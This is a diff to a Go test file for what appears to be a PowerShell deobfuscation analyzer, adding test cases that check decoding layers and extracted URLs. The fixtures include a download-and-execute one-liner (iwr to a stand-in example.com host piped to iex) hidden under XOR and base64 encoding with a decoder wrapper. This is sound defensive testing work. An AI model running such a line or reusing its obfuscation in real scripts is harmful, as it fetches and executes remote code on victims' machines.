@@ -11,6 +11,7 @@ import (
 	"runtime/debug"
 	"runtime/metrics"
 	"slices"
+	"strconv"
 	"strings"
 	"testing"
 	"time"
@@ -669,13 +670,13 @@ func TestRunDecodedText(t *testing.T) {
 	}
 	utf16 := `[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('` + encoded(plain) + `'))`
 	for in, want := range map[string]string{
-		`foo (` + text(hidden) + `)`:                       "fold, base64 (utf-8), iex",
-		`foo (` + text(plain) + `);foo`:                    "fold, base64 (utf-8)",
-		`$t=` + text(hidden) + `;iex $t`:                   "fold, iex, iex",
-		`$t=` + text(hidden) + `;foo;iex $t`:               "fold, base64 (utf-8), iex",
-		`foo (` + text(hidden) + `) (` + text("b c") + `)`: "fold, base64 (utf-8), iex, bytes",
-		`foo (` + utf16 + `)`:                              "fold, base64 (utf-16le)",
-		`iex (` + utf16 + `)`:                              "base64 (utf-16le), iex",
+		`foo (` + text(hidden) + `)`:                                "fold, base64 (utf-8), iex",
+		`foo (` + text(plain) + `);foo`:                             "fold, base64 (utf-8)",
+		`$t=` + text(hidden) + `;iex $t`:                            "fold, iex, iex",
+		`$t=` + text(hidden) + `;foo;iex $t`:                        "fold, base64 (utf-8), iex",
+		`foo (` + text(hidden) + `) (` + text("Write-Host b") + `)`: "fold, base64 (utf-8), iex, bytes",
+		`foo (` + utf16 + `)`:                                       "fold, base64 (utf-16le)",
+		`iex (` + utf16 + `)`:                                       "base64 (utf-16le), iex",
 	} {
 		r := Run(in, Options{})
 		var got []string
@@ -688,6 +689,30 @@ func TestRunDecodedText(t *testing.T) {
 		if len(r.IOCs) != 1 || !hasIOC(r, "url", "http://example.com/a") {
 			t.Errorf("Run(%q): %+v", in, r.IOCs)
 		}
+	}
+	// What a decoder reads in the script as it was is not lost when the fold
+	// makes text of it that means nothing without the code that is left.
+	const payload = `iwr http://p.example.com/x|iex`
+	key3 := []byte(payload)
+	var list []string
+	for i := range key3 {
+		key3[i] ^= 3
+		list = append(list, strconv.Itoa(int(key3[i])))
+	}
+	const dec = `function dec($s){-join($s.ToCharArray()|%{[char]([int]$_ -bxor 3)})}; `
+	r := Run(dec+`iex (dec ([Text.Encoding]::ASCII.GetString([byte[]](`+strings.Join(list, ",")+`))))`, Options{})
+	if len(r.Layers) != 2 || last(r) != payload || r.Layers[1].Technique != "byte-array (xor 0x03)" || len(r.IOCs) != 1 {
+		t.Errorf("layers %s, %+v", layersOf(r), r.IOCs)
+	}
+	// No decoder knows the key of base64. Nothing false comes out.
+	r = Run(dec+`iex (dec (`+text(string(key3))+`))`, Options{})
+	if len(r.Layers) != 1 || len(r.IOCs) != 0 {
+		t.Errorf("layers %s, %+v", layersOf(r), r.IOCs)
+	}
+	// Nor from the bytes of what has been worked out.
+	r = Run(`foo (-join([Convert]::FromBase64String('`+base64.StdEncoding.EncodeToString(key3)+`')|%{[char]($_ -bxor 3)}))`, Options{})
+	if len(r.Layers) != 1 || !hasIOC(r, "url", "http://p.example.com/x|iex") {
+		t.Errorf("layers %s, %+v", layersOf(r), r.IOCs)
 	}
 	// A character that a number stands for makes no text of bytes.
 	if r := Run(`foo ('it'+[char]39+'s a long story')`, Options{}); len(r.Layers) != 1 {
